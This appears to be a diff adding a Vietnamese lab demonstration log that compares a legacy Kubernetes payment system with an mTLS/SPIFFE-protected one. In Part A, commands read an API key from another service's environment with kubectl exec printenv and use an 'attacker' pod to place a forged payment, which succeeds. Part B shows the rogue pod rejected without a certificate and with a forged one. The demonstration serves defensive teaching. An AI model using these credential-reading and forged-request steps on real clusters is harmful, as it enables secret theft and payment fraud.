@@ -1,0 +1,63 @@
+payment-svc: HTTP 200 sau 0.002815s
+
+── Phần A. Hệ thống cũ
+
+── Bước 1. Lấy key từ report-svc
+
+$ kubectl -n p0 exec deploy/report-svc -- printenv | cut -d= -f1 | grep -E 'API_KEY|DATABASE_URL'
+API_KEY
+DATABASE_URL
+
+$ P0KEY=$(kubectl -n p0 exec deploy/report-svc -- printenv API_KEY)
+
+── Bước 2. Tạo một đơn hàng để làm mồi.
+
+$ OID=$(kubectl -n rogue exec attacker -- wget -qO- --header 'content-type: application/json' \
+  --post-data '{"customer":"alice","item":"book","amount":10,"card_number":"4111111111111111"}' \
+  http://order-svc.p0.svc:8080/orders | jq -r .order_id); echo $OID
+1d695207-e951-4327-a5e9-aa5abfb23053
+
+── Bước 3. Pod lạ tự tạo thanh toán.
+
+$ kubectl -n rogue exec attacker -- wget -S -O- --header "x-api-key: $P0KEY" --header 'content-type: application/json' \
+  --post-data "{\"order_id\":\"$OID\",\"amount\":5,\"card_number\":\"4000000000000002\"}" \
+  http://payment-svc.p0.svc:8080/payments 2>&1 | grep -E 'HTTP/|payment_id'
+{"payment_id":"94e060d2-9347-4258-96fc-6d391f45f02c"}  HTTP/1.1 201 Created
+
+$ kubectl -n p0 logs deploy/payment-svc --tail=1
+{"ts": 1798599045.2371354, "service": "payment-svc", "baseline": "P0", "event": "allow", "action": "payments:create", "payment_id": "94e060d2-9347-4258-96fc-6d391f45f02c", "caller_ip": "10.42.1.136"}
+
+── Phần B. Hệ thống mới
+
+── Bước 4. Đối chứng: dịch vụ thật gọi được
+
+$ tk shop $OR call $HZ --expect $PAYMENT | jq '{local_spiffe_id, server_spiffe_id, tls_version, cipher, status}'
+{
+  "local_spiffe_id": "spiffe://nt2205.lab/ns/shop/sa/order-svc",
+  "server_spiffe_id": "spiffe://nt2205.lab/ns/shop/sa/payment-svc",
+  "tls_version": "TLSv1.3",
+  "cipher": "TLS_AES_256_GCM_SHA384",
+  "status": 200
+}
+
+── Bước 5. Pod lạ, không có chứng chỉ
+
+$ nocert
+verify error:num=20:unable to get local issuer certificate
+8027E5A7007D0000:error:0A000126:SSL routines::unexpected eof while reading:../ssl/record/rec_layer_s3.c:698:
+
+$ authn
+command terminated with exit code 1
+{"decision":"deny","reason":"no_client_certificate","transport_peer":null}
+
+── Bước 6. Pod lạ tự làm chứng chỉ mang tên order-svc
+
+$ fake $ORDER
+issuer=O = attacker
+X509v3 Subject Alternative Name: 
+    URI:spiffe://nt2205.lab/ns/shop/sa/order-svc
+
+$ mtls_fake; authn
+command terminated with exit code 104
+read:errno=104
+{"decision":"deny","reason":"chain_untrusted","transport_peer":null}
